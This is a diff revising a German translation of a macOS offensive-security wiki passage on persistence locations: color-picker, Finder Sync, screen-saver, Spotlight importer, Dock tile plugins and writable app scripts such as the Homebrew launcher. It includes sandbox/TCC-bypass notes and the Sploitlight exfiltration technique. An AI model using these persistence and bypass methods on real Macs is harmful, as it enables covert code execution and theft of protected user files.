+  - Auslöser: Das Farbauswahlwerkzeug verwenden
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="description--exploit"></span>Beschreibung und Exploit
 
-**Kompilieren Sie ein Farbwähler-Bundle** mit Ihrem Code (Sie können beispielsweise [**dieses hier verwenden**](https://github.com/viktorstrate/color-picker-plus)), fügen Sie einen constructor hinzu (wie im Abschnitt [Bildschirmschoner](macos-auto-start-locations.md#screen-saver)) und kopieren Sie das Bundle nach `~/Library/ColorPickers`.<sup>[[20]](#references)</sup>
+**Kompilieren Sie ein Farbauswahlwerkzeug** als Bundle mit Ihrem Code (Sie könnten beispielsweise [**dieses hier**](https://github.com/viktorstrate/color-picker-plus)] verwenden), fügen Sie einen Konstruktor hinzu (wie im [Abschnitt über Bildschirmschoner](macos-auto-start-locations.md#screen-saver)) und kopieren Sie das Bundle nach `~/Library/ColorPickers`.<sup>[[20]](#references)</sup>
 
-Wenn der Farbwähler dann ausgelöst wird, sollte auch Ihr Bundle ausgeführt werden.
+Wenn das Farbauswahlwerkzeug anschließend aufgerufen wird, sollte auch Ihr Bundle ausgeführt werden.
 
-Dies setzt voraus, dass eine kompatible App das System-Farbpanel öffnet und den installierten Farbwähler auswählt. [Apples Anleitung zum Farbpanel](https://developer.apple.com/library/archive/documentation/Cocoa/Conceptual/DrawColor/Tasks/AddingColorPickers.html) beschreibt die Speicherorte für ältere Bundles. Eine lokale Pfadprüfung fand den älteren XPC-Dienst für Farbwähler, aber auf dem Research-Mac war kein Farbwähler installiert oder geladen. Leiten Sie allein aus dem Pfad keinen TCC bypass ab.
+Dies setzt voraus, dass eine kompatible App das Farbauswahlfenster des Systems öffnet und das installierte Farbauswahlwerkzeug auswählt. [Apples Leitfaden zum Farbauswahlfenster](https://developer.apple.com/library/archive/documentation/Cocoa/Conceptual/DrawColor/Tasks/AddingColorPickers.html) beschreibt die Speicherorte für die älteren Bundles. Bei einer lokalen Prüfung der Pfade wurde der ältere XPC-Dienst für Farbauswahlwerkzeuge gefunden, auf dem für die Untersuchung verwendeten Mac war jedoch kein Farbauswahlwerkzeug installiert oder geladen; schließen Sie aus dem Pfad allein nicht auf eine TCC-Umgehung.
 
-Beachten Sie, dass die Binärdatei, die Ihre Library lädt, eine **sehr restriktive sandbox** hat: `/System/Library/Frameworks/AppKit.framework/Versions/C/XPCServices/LegacyExternalColorPickerService-x86_64.xpc/Contents/MacOS/LegacyExternalColorPickerService-x86_64`
+Beachten Sie, dass die Binärdatei, die Ihre Bibliothek lädt, einer **sehr restriktiven Sandbox** unterliegt: `/System/Library/Frameworks/AppKit.framework/Versions/C/XPCServices/LegacyExternalColorPickerService-x86_64.xpc/Contents/MacOS/LegacyExternalColorPickerService-x86_64`
 
 ```bash
 [Key] com.apple.security.temporary-exception.sbpl
@@ -1342,58 +1342,58 @@ Beachten Sie, dass die Binärdatei, die Ihre Library lädt, eine **sehr restrikt
 			[String] (allow file-read* (extension "com.apple.app-sandbox.read"))
 ```
 
-### Finder Sync Plugins
+### Finder-Sync-Plugins
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0026/](https://theevilbit.github.io/beyond/beyond_0026/)<sup>[[21]](#references)</sup>\
-**Writeup**: [https://objective-see.org/blog/blog_0x11.html](https://objective-see.org/blog/blog_0x11.html)<sup>[[22]](#references)</sup>
+**Ausarbeitung**: [https://theevilbit.github.io/beyond/beyond_0026/](https://theevilbit.github.io/beyond/beyond_0026/)<sup>[[21]](#references)</sup>\
+**Ausarbeitung**: [https://objective-see.org/blog/blog_0x11.html](https://objective-see.org/blog/blog_0x11.html)<sup>[[22]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: **Nein, da Sie Ihre eigene App ausführen müssen**
-- TCC bypass: Hängt von der Sandbox und den Berechtigungen der aktivierten Extension ab; ein allgemeiner Bypass wurde nicht nachgewiesen.
+- Nützlich, um die Sandbox zu umgehen: **Nein, da du deine eigene App ausführen musst**
+- TCC-Umgehung: Hängt von der Sandbox und den Berechtigungen der aktivierten Erweiterung ab; eine allgemeine Umgehungsmöglichkeit ist nicht bekannt.
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-17"></span>Speicherort
 
 - Eine bestimmte App
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="description--exploit-1"></span>Beschreibung und Exploit
 
-Ein Anwendungsbeispiel mit einer Finder Sync Extension [**finden Sie hier**](https://github.com/D00MFist/InSync).
+Ein Anwendungsbeispiel mit einer Finder-Sync-Erweiterung [**findest du hier**](https://github.com/D00MFist/InSync).
 
-Anwendungen können `Finder Sync Extensions` enthalten. Diese Extension wird in eine Anwendung eingebunden, die ausgeführt wird. Damit die Extension ihren Code ausführen kann, **muss sie mit einem gültigen Apple-Entwicklerzertifikat signiert sein**, sie muss **sandboxed** sein (wobei weniger strenge Ausnahmen hinzugefügt werden können) und sie muss mit etwas wie dem Folgenden registriert werden:<sup>[[21]](#references)[[22]](#references)</sup>
+Anwendungen können `Finder Sync Extensions` haben. Diese Erweiterung befindet sich innerhalb einer Anwendung, die ausgeführt wird. Damit die Erweiterung ihren Code ausführen kann, **muss sie außerdem** mit einem gültigen Apple-Entwicklerzertifikat signiert sein, in einer **Sandbox ausgeführt werden** (wobei Ausnahmen mit weniger strengen Einschränkungen hinzugefügt werden können) und etwa wie folgt registriert werden:<sup>[[21]](#references)[[22]](#references)</sup>
 
-Eine installierte Extension muss außerdem **aktiviert** und für einen relevanten Finder-Speicherort oder ein entsprechendes Element aufgerufen werden; das Schreiben eines beliebigen `.appex`-Bundles reicht nicht aus. [Apples Finder Sync API](https://developer.apple.com/documentation/findersync/fifindersynccontroller/isextensionenabled) stellt den Aktivierungsstatus bereit. Die folgenden `pluginkit`-Befehle veranschaulichen die explizite Registrierung und Aktivierung, nicht einen automatischen Start allein durch das Vorhandensein einer Datei. Dieser Ansatz wurde anhand der Dokumentation überprüft; auf dem Forschungs-Mac wurde keine neue Extension installiert oder aktiviert.
+Eine installierte Erweiterung muss außerdem **aktiviert** sein und für einen relevanten Finder-Speicherort oder ein relevantes Element aufgerufen werden; ein beliebiges `.appex`-Bundle zu schreiben, reicht nicht aus. [Apples Finder-Sync-API](https://developer.apple.com/documentation/findersync/fifindersynccontroller/isextensionenabled) macht den Aktivierungsstatus zugänglich. Die folgenden `pluginkit`-Befehle veranschaulichen die explizite Registrierung und Aktivierung, keinen automatischen Start allein durch das Ablegen einer Datei. Dieser Weg wurde anhand der Dokumentation geprüft; auf dem für die Untersuchung verwendeten Mac wurde keine neue Erweiterung installiert oder aktiviert.
 
 ```bash
 pluginkit -a /Applications/FindIt.app/Contents/PlugIns/FindItSync.appex
 pluginkit -e use -i com.example.InSync.InSync
 ```
 
-### Bildschirmschoner
+### <span class="translation-source-anchor" id="screen-saver"></span>Bildschirmschoner
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0016/](https://theevilbit.github.io/beyond/beyond_0016/)<sup>[[23]](#references)</sup>\
-Writeup: [https://posts.specterops.io/saving-your-access-d562bf5bf90b](https://posts.specterops.io/saving-your-access-d562bf5bf90b)<sup>[[24]](#references)</sup>
+Artikel: [https://theevilbit.github.io/beyond/beyond_0016/](https://theevilbit.github.io/beyond/beyond_0016/)<sup>[[23]](#references)</sup>\
+Artikel: [https://posts.specterops.io/saving-your-access-d562bf5bf90b](https://posts.specterops.io/saving-your-access-d562bf5bf90b)<sup>[[24]](#references)</sup>
 
 - Nützlich, um die Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
-  - Allerdings landest du in einer gewöhnlichen Application-Sandbox
-- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
+  - Du landest jedoch in einer gewöhnlichen Anwendungssandbox
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-18"></span>Speicherort
 
 - `/System/Library/Screen Savers`
-  - Root erforderlich
-  - **Auslöser**: Bildschirmschoner auswählen
+  - Root-Rechte erforderlich
+  - **Auslöser**: Den Bildschirmschoner auswählen
 - `/Library/Screen Savers`
-  - Root erforderlich
-  - **Auslöser**: Bildschirmschoner auswählen
+  - Root-Rechte erforderlich
+  - **Auslöser**: Den Bildschirmschoner auswählen
 - `~/Library/Screen Savers`
-  - **Auslöser**: Bildschirmschoner auswählen
+  - **Auslöser**: Den Bildschirmschoner auswählen
 
 <figure><img src="../images/image (38).png" alt="" width="375"><figcaption></figcaption></figure>
 
-#### Beschreibung & Exploit
+#### <span class="translation-source-anchor" id="description--exploit-2"></span>Beschreibung & Exploit
 
-Erstelle ein neues Projekt in Xcode und wähle die Vorlage aus, um einen neuen **Bildschirmschoner** zu erstellen. Füge dann deinen Code hinzu, zum Beispiel den folgenden Code, um Logs zu erzeugen.<sup>[[23]](#references)[[24]](#references)</sup>
+Erstelle ein neues Projekt in Xcode und wähle die Vorlage zum Erstellen eines neuen **Bildschirmschoners** aus. Füge dann deinen Code hinzu, zum Beispiel den folgenden Code zum Erzeugen von Logs.<sup>[[23]](#references)[[24]](#references)</sup>
 
-Führe **Build** aus und kopiere das `.saver`-Bundle nach **`~/Library/Screen Savers`**. Öffne dann die Bildschirmschoner-GUI und klicke einfach darauf. Dadurch sollten zahlreiche Logs erzeugt werden:
+**Erstelle einen Build** davon und kopiere das `.saver`-Bundle nach **`~/Library/Screen Savers`**. Öffne dann die Benutzeroberfläche für Bildschirmschoner. Wenn du einfach darauf klickst, sollten zahlreiche Logs erzeugt werden:
 
 ```bash
 sudo log stream --style syslog --predicate 'eventMessage CONTAINS[c] "hello_screensaver"'
@@ -1405,9 +1405,9 @@ Timestamp                       (process)[PID]
 ```
 
 > [!CAUTION]
-> Beachte, dass du dich **innerhalb der allgemeinen App-Sandbox** befindest, da du in den Entitlements der Binärdatei, die diesen Code lädt (`/System/Library/Frameworks/ScreenSaver.framework/PlugIns/legacyScreenSaver.appex/Contents/MacOS/legacyScreenSaver`), **`com.apple.security.app-sandbox`** findest.
+> Beachte, dass du in den Entitlements der Binärdatei, die diesen Code lädt (`/System/Library/Frameworks/ScreenSaver.framework/PlugIns/legacyScreenSaver.appex/Contents/MacOS/legacyScreenSaver`), **`com.apple.security.app-sandbox`** findest und dich deshalb **innerhalb der gewöhnlichen Anwendungssandbox** befindest.
 
-Bildschirmschoner-Code:
+Saver-Code:
 
 ```objectivec
 //
@@ -1477,35 +1477,35 @@ void custom(int argc, const char **argv) {
 
 ### Spotlight-Plugins
 
-writeup: [https://theevilbit.github.io/beyond/beyond_0011/](https://theevilbit.github.io/beyond/beyond_0011/)<sup>[[25]](#references)</sup>
+Ausarbeitung: [https://theevilbit.github.io/beyond/beyond_0011/](https://theevilbit.github.io/beyond/beyond_0011/)<sup>[[25]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [🟠](https://emojipedia.org/large-orange-circle)
-  - Allerdings landet man in einer App-Sandbox
-- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Die Sandbox scheint sehr eingeschränkt zu sein
+- Nützlich zur Umgehung der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
+  - Sie landen jedoch in einer Anwendungssandbox.
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
+  - Die Sandbox scheint sehr eingeschränkt zu sein.
 
-#### Speicherorte
+#### <span class="translation-source-anchor" id="location-19"></span>Speicherorte
 
 - `~/Library/Spotlight/`
-  - **Auslöser**: Eine neue Datei mit einer von dem Spotlight-Plugin verwalteten Erweiterung wird erstellt.
+  - **Auslöser**: Eine neue Datei mit einer vom Spotlight-Plugin verwalteten Erweiterung wird erstellt.
 - `/Library/Spotlight/`
-  - **Auslöser**: Eine neue Datei mit einer von dem Spotlight-Plugin verwalteten Erweiterung wird erstellt.
+  - **Auslöser**: Eine neue Datei mit einer vom Spotlight-Plugin verwalteten Erweiterung wird erstellt.
   - Root erforderlich
 - `/System/Library/Spotlight/`
-  - **Auslöser**: Eine neue Datei mit einer von dem Spotlight-Plugin verwalteten Erweiterung wird erstellt.
+  - **Auslöser**: Eine neue Datei mit einer vom Spotlight-Plugin verwalteten Erweiterung wird erstellt.
   - Root erforderlich
 - `Some.app/Contents/Library/Spotlight/`
-  - **Auslöser**: Eine neue Datei mit einer von dem Spotlight-Plugin verwalteten Erweiterung wird erstellt.
+  - **Auslöser**: Eine neue Datei mit einer vom Spotlight-Plugin verwalteten Erweiterung wird erstellt.
   - Neue App erforderlich
 
-#### Beschreibung und Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-12"></span>Beschreibung und Ausnutzung
 
-Spotlight ist die integrierte Suchfunktion von macOS, die Benutzern **schnellen und umfassenden Zugriff auf Daten auf ihren Computern** ermöglichen soll.\
-Um diese schnelle Suche zu ermöglichen, verwaltet Spotlight eine **proprietäre Datenbank** und erstellt einen Index, indem es **die meisten Dateien analysiert**. So lassen sich Dateinamen und Dateiinhalt schnell durchsuchen.<sup>[[25]](#references)</sup>
+Spotlight ist die integrierte Suchfunktion von macOS. Sie soll Nutzern **schnellen und umfassenden Zugriff auf die Daten auf ihren Computern** ermöglichen.\
+Um diese schnelle Suche zu ermöglichen, unterhält Spotlight eine **proprietäre Datenbank** und erstellt einen Index, indem es **die meisten Dateien analysiert**. So lassen sich sowohl Dateinamen als auch Dateiinhalte schnell durchsuchen.<sup>[[25]](#references)</sup>
 
-Der zugrunde liegende Mechanismus von Spotlight umfasst einen zentralen Prozess namens „mds“, kurz für **„metadata server“**. Dieser Prozess steuert den gesamten Spotlight-Dienst. Ergänzend dazu führen mehrere „mdworker“-Daemons verschiedene Wartungsaufgaben aus, etwa das Indizieren unterschiedlicher Dateitypen (`ps -ef | grep mdworker`). Möglich wird dies durch Spotlight-Importer-Plugins oder **„.mdimporter-Bundles**“, mit denen Spotlight Inhalte verschiedenster Dateiformate verstehen und indizieren kann.
+Der zugrunde liegende Mechanismus von Spotlight umfasst einen zentralen Prozess namens „mds“, was für **„Metadatenserver“ steht.** Dieser Prozess koordiniert den gesamten Spotlight-Dienst. Hinzu kommen mehrere „mdworker“-Daemons, die verschiedene Wartungsaufgaben übernehmen, etwa die Indizierung unterschiedlicher Dateitypen (`ps -ef | grep mdworker`). Diese Aufgaben werden durch Spotlight-Importer-Plugins oder **„.mdimporter-Bundles**“ ermöglicht. Sie versetzen Spotlight in die Lage, Inhalte verschiedenster Dateiformate zu verstehen und zu indizieren.
 
-Die Plugins oder **`.mdimporter`**-Bundles befinden sich an den zuvor genannten Speicherorten. Ein neues Bundle muss erkannt werden und zu einem Dateityp passen; außerdem muss Spotlight tatsächlich eine passende Datei indizieren. Das bloße Kopieren eines Bundles beweist nicht, dass es geladen wurde. Die [MDImporter-Referenz von Apple](https://developer.apple.com/documentation/coreservices/file_metadata/mdimporter) verknüpft das Laden mit einer geeigneten geänderten Datei. Die Ausführung von Spotlight-Importern unter macOS 26 wurde hier nicht getestet.
+Die Plugins oder **`.mdimporter`**-Bundles befinden sich an den zuvor genannten Orten. Ein neues Bundle muss erkannt werden und zu einem Dateityp passen; außerdem muss Spotlight tatsächlich eine passende Datei indizieren. Das bloße Kopieren eines Bundles beweist nicht, dass es geladen wurde. [Apples MDImporter-Referenz](https://developer.apple.com/documentation/coreservices/file_metadata/mdimporter) knüpft das Laden an eine geeignete geänderte Datei. Die Ausführung von Spotlight-Importern unter macOS 26 wurde hier nicht getestet.
 
 Es ist möglich, **alle geladenen `mdimporters` zu finden**, indem man Folgendes ausführt:
 
@@ -1518,7 +1518,7 @@ Paths: id(501) (
     [...]
 ```
 
-Und zum Beispiel wird **/Library/Spotlight/iBooksAuthor.mdimporter** verwendet, um solche Dateitypen (unter anderem mit den Erweiterungen `.iba` und `.book`) zu analysieren:
+Und beispielsweise wird **/Library/Spotlight/iBooksAuthor.mdimporter** verwendet, um diese Dateitypen zu parsen (unter anderem mit den Erweiterungen `.iba` und `.book`):
 
 ```json
 plutil -p /Library/Spotlight/iBooksAuthor.mdimporter/Contents/Info.plist
@@ -1557,61 +1557,61 @@ plutil -p /Library/Spotlight/iBooksAuthor.mdimporter/Contents/Info.plist
 ```
 
 > [!CAUTION]
-> Wenn du die Plist eines anderen `mdimporter` überprüfst, findest du möglicherweise keinen Eintrag **`UTTypeConformsTo`**. Das liegt daran, dass es sich um einen integrierten _Uniform Type Identifier_ ([UTI](https://en.wikipedia.org/wiki/Uniform_Type_Identifier)) handelt, für den keine Erweiterungen angegeben werden müssen.
+> Wenn du die Plist anderer `mdimporter` prüfst, findest du den Eintrag **`UTTypeConformsTo`** möglicherweise nicht. Das liegt daran, dass es sich um einen integrierten _Uniform Type Identifier_ ([UTI](https://en.wikipedia.org/wiki/Uniform_Type_Identifier)) handelt, für den keine Dateiendungen angegeben werden müssen.
 >
-> Außerdem haben die standardmäßigen System-Plugins immer Vorrang. Ein Angreifer kann daher nur auf Dateien zugreifen, die nicht bereits von Apples eigenen `mdimporters` indexiert werden.
+> Außerdem haben die standardmäßigen System-Plug-ins immer Vorrang. Ein Angreifer kann daher nur auf Dateien zugreifen, die nicht bereits von Apples eigenen `mdimporters` indiziert werden.
 
-Um einen eigenen Importer zu erstellen, kannst du mit diesem Projekt beginnen: [https://github.com/megrimm/pd-spotlight-importer](https://github.com/megrimm/pd-spotlight-importer). Ändere anschließend den Namen und **`CFBundleDocumentTypes`** und füge **`UTImportedTypeDeclarations`** hinzu, damit die gewünschte Erweiterung unterstützt wird. Trage diese außerdem in **`schema.xml`** ein.\
-Ändere dann den Code der Funktion **`GetMetadataForFile`**, damit deine Payload ausgeführt wird, wenn eine Datei mit der verarbeiteten Erweiterung erstellt wird.
+Um einen eigenen Importer zu erstellen, können Sie mit diesem Projekt beginnen: [https://github.com/megrimm/pd-spotlight-importer](https://github.com/megrimm/pd-spotlight-importer). Ändern Sie anschließend den Namen und **`CFBundleDocumentTypes`** und fügen Sie **`UTImportedTypeDeclarations`** hinzu, damit der Importer die gewünschte Dateiendung unterstützt. Tragen Sie diese Änderungen auch in **`schema.xml`** ein.\
+**Ändern** Sie dann den Code der Funktion **`GetMetadataForFile`** so, dass Ihre Payload ausgeführt wird, wenn eine Datei mit der verarbeiteten Dateiendung erstellt wird.
 
-Zum Schluss **erstelle deinen neuen `.mdimporter` und kopiere ihn** an einen der drei zuvor genannten Speicherorte. Ob er geladen wurde, kannst du **anhand der Logs überwachen** oder mit **`mdimport -L`** überprüfen.
+**Baue und kopiere deinen neuen `.mdimporter`** schließlich an einen der drei zuvor genannten Orte. Ob er geladen wurde, kannst du prüfen, indem du **die Logs überwachst** oder **`mdimport -L`** ausführst.
 
 > [!TIP]
-> Obwohl die Sandbox des Importers sehr restriktiv ist, indexiert `mdworker` Dateien mit **privilegiertem Lesezugriff**. Ein bösartiger `.mdimporter` kann daher den *Inhalt* von Dateien an TCC-geschützten Speicherorten (Downloads, Pictures, Desktop, …) lesen und gesammelte Metadaten ohne TCC-Abfrage exfiltrieren – der **„Sploitlight“-TCC-Bypass (CVE-2025-31199)**, der in macOS Sequoia 15.4 behoben wurde.<sup>[[55]](#references)</sup>
+> Obwohl die Sandbox des Importers sehr restriktiv ist, indiziert `mdworker` Dateien mit **privilegiertem Lesezugriff**. Ein bösartiger `.mdimporter` kann daher den *Inhalt* von Dateien an TCC-geschützten Orten (Downloads, Bilder, Schreibtisch, …) lesen und gesammelte Metadaten ohne TCC-Abfrage exfiltrieren — der **„Sploitlight“-TCC-Bypass (CVE-2025-31199)**, der in macOS Sequoia 15.4 behoben wurde.<sup>[[55]](#references)</sup>
 
-Informationen zur separaten macOS-26-Technik, geschützte Bytes in **Darwin notification names** statt in System-Logs zu übertragen, findest du unter [Spotlight importer leakage via Darwin notification names](macos-security-and-privilege-escalation/macos-security-protections/macos-tcc/macos-tcc-bypasses/#spotlight-importer-leakage-via-darwin-notification-names).<sup>[[57]](#references)</sup>
+Die eigenständige macOS-26-Technik, bei der geschützte Bytes statt über System-Logs über **Darwin-Benachrichtigungsnamen** übertragen werden, wird unter [Datenabfluss durch Spotlight-Importer über Darwin-Benachrichtigungsnamen](macos-security-and-privilege-escalation/macos-security-protections/macos-tcc/macos-tcc-bypasses/#spotlight-importer-leakage-via-darwin-notification-names) beschrieben.<sup>[[57]](#references)</sup>
 
-### ~~Preference Pane~~
+### <span class="translation-source-anchor" id="preference-pane"></span>~~Einstellungsbereich~~
 
 > [!CAUTION]
-> Es sieht nicht so aus, als würde das noch funktionieren.
+> Es sieht so aus, als würde das nicht mehr funktionieren.
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0009/](https://theevilbit.github.io/beyond/beyond_0009/)<sup>[[26]](#references)</sup>
+Bericht: [https://theevilbit.github.io/beyond/beyond_0009/](https://theevilbit.github.io/beyond/beyond_0009/)<sup>[[26]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
-  - Erfordert eine bestimmte Benutzeraktion
+- Nützlich zur Umgehung der Sandbox: [🟠](https://emojipedia.org/large-orange-circle)
+  - Erfordert eine bestimmte Aktion des Benutzers
 - TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-20"></span>Speicherort
 
 - **`/System/Library/PreferencePanes`**
 - **`/Library/PreferencePanes`**
 - **`~/Library/PreferencePanes`**
 
-#### Beschreibung
+#### <span class="translation-source-anchor" id="description-5"></span>Beschreibung
 
-Es sieht nicht so aus, als würde das noch funktionieren.<sup>[[26]](#references)</sup>
+Es sieht so aus, als würde das nicht mehr funktionieren.<sup>[[26]](#references)</sup>
 
-### Application Script Files
+### <span class="translation-source-anchor" id="application-script-files"></span>Skriptdateien von Anwendungen
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0010/](https://theevilbit.github.io/beyond/beyond_0010/)<sup>[[37]](#references)</sup>
+Bericht: [https://theevilbit.github.io/beyond/beyond_0010/](https://theevilbit.github.io/beyond/beyond_0010/)<sup>[[37]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
-  - Die Zielanwendung muss jedoch installiert sein und vom Opfer ausgeführt/verwendet werden
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Die Zielanwendung muss jedoch installiert sein und vom Opfer gestartet oder verwendet werden
 - TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-21"></span>Speicherort
 
-Ein **interpretiertes Skript, das eine installierte Anwendung oder ein Tool tatsächlich ausführt** und das der Angreifer ändern kann. Überprüfe die Dateiberechtigungen und den aufrufenden Pfad; eine `.sh`- oder `.py`-Datei allein reicht als Nachweis nicht aus. Apples [Code-Signing-Leitfaden](https://developer.apple.com/library/archive/documentation/Security/Conceptual/CodeSigningGuide/Procedures/Procedures.html) besagt, dass signierte App-Bundles Ressourcen, einschließlich Skripten, versiegeln. Änderungen an einem Skript im Bundle brechen diese Versiegelung und können bei der Validierung des Bundles erkannt oder blockiert werden. Ein externes Skript wie der Launcher von Homebrew unterliegt einem anderen Signatur- und Vertrauensverhalten. Zu den historischen Beispielen aus dem Writeup gehören:
+Ein **interpretiertes Skript, das eine installierte Anwendung oder ein installiertes Tool tatsächlich ausführt** und das der Akteur verändern kann. Prüfe die Berechtigungen der Datei und den Aufrufpfad; allein eine `.sh`- oder `.py`-Datei zu finden, reicht nicht aus. Laut Apples [Leitfaden zur Codesignierung](https://developer.apple.com/library/archive/documentation/Security/Conceptual/CodeSigningGuide/Procedures/Procedures.html) sind die Ressourcen signierter App-Bundles, einschließlich Skripten, durch die Signatur geschützt. Wird ein Skript innerhalb des Bundles bearbeitet, ist dieser Schutz nicht mehr intakt; die Änderung kann bei der Validierung des Bundles erkannt oder blockiert werden. Bei einem externen Skript wie dem Launcher von Homebrew gelten andere Bedingungen für Signierung und Vertrauenswürdigkeit. Zu den historischen Beispielen aus dem Bericht gehören:
 
-- **`/Applications/Sublime Text.app/Contents/MacOS/sublime.py`** – ein Skript, das von älteren Sublime-Text-Versionen verwendet wurde; die Datei und ihre Verwendung beim Start müssen für die installierte Version überprüft werden. Auf dem Test-Mac war sie nicht vorhanden.
-- **`/opt/homebrew/bin/brew`** (Apple Silicon) oder **`/usr/local/bin/brew`** (Intel) – ein Bash-Launcher, der ausgeführt wird, wenn der entsprechende `brew`-Pfad aufgerufen wird, sofern er installiert und für den Angreifer beschreibbar ist. Auf dem Test-Mac war `/opt/homebrew/bin/brew` ein beschreibbares Bash-Skript; dies ist eine lokale Beobachtung und keine allgemeine Aussage zu Homebrew-Berechtigungen.
-- **IDLEs `idlemain.py`** innerhalb eines Python-App-Bundles – zum Schreiben sind möglicherweise Administratorrechte erforderlich, wird jedoch mit der Identität des IDLE-Benutzers ausgeführt.
-- **`/Library/Application Support/Wireshark/ChmodBPF/ChmodBPF`** – ein historisches Shell-Skript, das mit Root-Rechten ausgeführt wurde, wenn der entsprechende `org.wireshark.ChmodBPF`-launchd-Job installiert ist. Das Skript und der Job waren auf dem Test-Mac nicht vorhanden.
+- **`/Applications/Sublime Text.app/Contents/MacOS/sublime.py`** – ein Skript, das von älteren Versionen von Sublime Text verwendet wurde; für die installierte Version müssen die Datei und ihre Verwendung beim Start überprüft werden. Auf dem Test-Mac war es nicht vorhanden.
+- **`/opt/homebrew/bin/brew`** (Apple Silicon) oder **`/usr/local/bin/brew`** (Intel) – ein Bash-Launcher, der ausgeführt wird, wenn dieser `brew`-Pfad aufgerufen wird, sofern er installiert ist und der Akteur Schreibzugriff darauf hat. `/opt/homebrew/bin/brew` war auf dem Test-Mac ein beschreibbares Bash-Skript; das ist eine lokale Beobachtung, keine allgemeine Regel für Homebrew-Berechtigungen.
+- **`idlemain.py` von IDLE** innerhalb eines Python-App-Bundles – zum Schreiben sind möglicherweise Administratorrechte erforderlich, ausgeführt wird es jedoch mit der Identität des IDLE-Benutzers.
+- **`/Library/Application Support/Wireshark/ChmodBPF/ChmodBPF`** – ein Shell-Skript, das früher mit Root-Rechten ausgeführt wurde, wenn der zugehörige `org.wireshark.ChmodBPF`-launchd-Job installiert war. Auf dem Test-Mac waren weder das Skript noch der Job vorhanden.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-13"></span>Beschreibung und Ausnutzung
 
-Manche Tools und Apps führen zur Laufzeit interpretierte Skripte aus. Ein beschreibbares Skript kann hinzugefügte Befehle ausführen, wenn sein spezifischer Aufrufer das nächste Mal gestartet wird, sofern Signaturvalidierung, Quarantäne und andere Prüfungen dies zulassen. Die ursprüngliche Untersuchung zeigte mehrere Installationen aus dem Jahr 2019; überprüfe ihre Pfade und Auslöser für die jeweilige Zielversion erneut.<sup>[[37]](#references)</sup>
+Manche Tools und Apps führen zur Laufzeit interpretierte Skripte aus. Ein beschreibbares Skript kann hinzugefügte Befehle ausführen, wenn es das nächste Mal von seinem jeweiligen Aufrufer gestartet wird, sofern Signaturvalidierung, Quarantäne und andere Prüfungen dies zulassen. Die ursprüngliche Untersuchung demonstrierte dies anhand mehrerer Installationen aus dem Jahr 2019; überprüfe deren Pfade und Auslöser für die jeweilige Zielversion erneut.<sup>[[37]](#references)</sup>
 
 ```python
 # Marker-only injection test on a COPY of Homebrew's launcher. The relocated
@@ -1629,26 +1629,26 @@ with tempfile.TemporaryDirectory(prefix='ht-script-copy-') as root:
     print('marker fired:', marker.exists())
 ```
 
-Dieser Kopiertest ergab `marker fired: True` unter macOS 26.5.2; der ursprüngliche Launcher blieb unverändert. Er belegt, dass der Einfügepunkt in der Kopie ausgeführt wird, nicht aber, dass ein modifiziertes, signiertes App-Bundle oder eine echte Homebrew-Installation alle Startprüfungen bestehen würde.
+Dieser Kopiertest erzeugte `marker fired: True` unter macOS 26.5.2; der ursprüngliche Launcher blieb unverändert. Er belegt, dass der Einfügepunkt in der Kopie ausgeführt wird, nicht aber, dass ein verändertes signiertes App-Bundle oder eine echte Homebrew-Installation sämtliche Startprüfungen bestehen würde.
 
-### Dock Tile Plugins
+### Dock-Tile-Plugins
 
-Bericht: [https://theevilbit.github.io/beyond/beyond_0032/](https://theevilbit.github.io/beyond/beyond_0032/)<sup>[[38]](#references)</sup>
+Ausführliche Beschreibung: [https://theevilbit.github.io/beyond/beyond_0032/](https://theevilbit.github.io/beyond/beyond_0032/)<sup>[[38]](#references)</sup>
 
-- Nützlich, um die sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Erfordert, dass eine App, die das Plug-in deklariert, gefunden/registriert und vom Dock verarbeitet wird
-  - Das Plugin wird in einen **Apple-signierten** helper geladen, der keine App-Sandbox-Berechtigung hat und bei dem die **library validation deaktiviert** ist. Dieser helper wurde in der zitierten Untersuchung nicht in der Benutzeroberfläche für Background Task Management angezeigt; die Sichtbarkeit sollte für die jeweilige Zielversion geprüft werden.
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Erfordert eine App, die das Plug-in deklariert, damit es vom Dock entdeckt/registriert und verarbeitet wird
+  - Das Plugin wird in einen **von Apple signierten** Helper geladen, der keine App-Sandbox-Entitlement hat und bei dem die **Library Validation deaktiviert** ist. Dieser Helper wurde in der zitierten Untersuchung nicht in der Benutzeroberfläche von Background Task Management angezeigt; seine Sichtbarkeit auf einer Zielversion sollte überprüft werden.
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-22"></span>Speicherort
 
